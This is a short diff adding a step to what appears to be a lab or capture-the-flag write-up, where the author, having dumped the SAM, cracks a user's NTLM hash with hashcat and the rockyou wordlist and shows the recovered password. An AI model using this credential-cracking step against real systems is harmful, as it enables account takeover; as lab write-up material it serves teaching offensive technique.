@@ -122,5 +122,13 @@ I can now dump the SAM and get the NTLM hashes for all the users
 
 # Access as `p.richardson` on `sql.hacksmarter`
 
+```python
+❯❯❯ hashcat 'c2c67b565cbf45f1c6b47c9d20ab138b' /usr/share/wordlists/rockyou.txt -m 1000
+
+c2c67b565cbf45f1c6b47c9d20ab138b:^^CThacker66
+```
+
+The hash cracked
+
 
 
